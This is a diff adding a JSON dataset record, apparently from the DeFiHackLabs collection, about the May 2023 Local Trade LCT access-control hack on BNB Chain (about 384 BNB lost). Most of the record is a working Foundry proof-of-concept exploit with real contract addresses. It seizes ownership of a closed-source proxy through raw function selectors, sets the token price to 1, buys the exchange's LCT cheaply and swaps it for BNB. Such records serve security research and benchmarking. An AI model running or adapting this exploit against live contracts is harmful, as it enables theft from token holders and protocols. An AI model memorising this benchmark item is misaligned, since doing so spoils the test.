@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20230524_local_trade_lct",
+  "slug": "localtradelct_swc103accesscon",
+  "vuln_type": "SWC-103-Access-Control",
+  "protocol_name": "Local Trade LCT",
+  "attack_date": "2023-05-24",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Local Trade LCT - Improper Access Control of Close-source contract - Lost: ~384 BNB - Lost: ~384 BNB",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @Analysis\n// https://twitter.com/numencyber/status/1661213691893944320\n// @TX\n// https://explorer.phalcon.xyz/tx/bsc/0x57b589f631f8ff20e2a89a649c4ec2e35be72eaecf155fdfde981c0fec2be5ba\n// https://explorer.phalcon.xyz/tx/bsc/0xbea605b238c85aabe5edc636219155d8c4879d6b05c48091cf1f7286bd4702ba\n// https://explorer.phalcon.xyz/tx/bsc/0x49a3038622bf6dc3672b1b7366382a2c513d713e06cb7c91ebb8e256ee300dfb\n// https://explorer.phalcon.xyz/tx/bsc/0x042b8dc879fa193acc79f55a02c08f276eaf1c4f7c66a33811fce2a4507cea63\n// @Summary\n// not open source; maybe inproper access control\n\ninterface LCTExchange {\n    function buyTokens() external payable;\n}\n\ncontract LCTExp is Test {\n    address victim_proxy = 0x303554d4D8Bd01f18C6fA4A8df3FF57A96071a41;\n    IPancakeRouter router = IPancakeRouter(payable(0x10ED43C718714eb63d5aA57B78B54704E256024E));\n    LCTExchange exchange = LCTExchange(0xcE3e12bD77DD54E20a18cB1B94667F3E697bea06);\n    IERC20 LCT = IERC20(0x5C65BAdf7F97345B7B92776b22255c973234EfE7);\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"bsc\", 28_460_897);\n        deal(address(this), 1 ether);\n    }\n\n    function testExp() external {\n        emit log_named_decimal_uint(\"[Start] Attacker BNB Balance\", address(this).balance, 18);\n\n        // Step1: get ownership\n        bytes4 selector1 = 0xb5863c10;\n        address temp = 0x0567F2323251f0Aab15c8dFb1967E4e8A7D42aeE; // seems just some random meaningless address\n        bytes memory data1 = new bytes(36);\n        assembly {\n            mstore(add(data1, 0x20), selector1)\n            mstore(add(data1, 0x24), temp)\n        }\n        (bool success1,) = victim_proxy.call(data1);\n        require(success1, \"change ownership failed\");\n\n        // Step2: manipulate price\n        bytes4 selector2 = 0x925d400c;\n        uint256 new_price = 1;\n        bytes memory data2 = new bytes(36);\n        assembly {\n            mstore(add(data2, 0x20), selector2)\n            mstore(add(data2, 0x24), new_price)\n        }\n        (bool success2,) = victim_proxy.call(data2);\n        require(success2, \"manipulate price failed\");\n\n        // Step3: buy cheap LCT\n        // emit log_named_decimal_uint(\"LCT Balance of Exchange\", LCT.balanceOf(address(exchange)), 18);\n        uint256 amount = LCT.balanceOf(address(exchange)) / 1e18;\n        exchange.buyTokens{value: amount}();\n        // emit log_named_decimal_uint(\"LCT Balance of contract\", LCT.balanceOf(address(this)), 18);\n\n        // Step4: swap cheap LCT to BNB in dex\n        LCT.approve(address(router), type(uint256).max);\n        address[] memory path = new address[](2);\n        path[0] = address(LCT);\n        path[1] = 0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c; // WBNB\n        router.swapExactTokensForETHSupportingFeeOnTransferTokens(\n            LCT.balanceOf(address(this)), 0, path, address(this), block.timestamp + 1000\n        );\n\n        emit log_named_decimal_uint(\"[End] Attacker BNB Balance\", address(this).balance, 18);\n    }\n\n    receive() external payable {}\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2023-05/LocalTrader_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~384 BNB"
+  }
+}
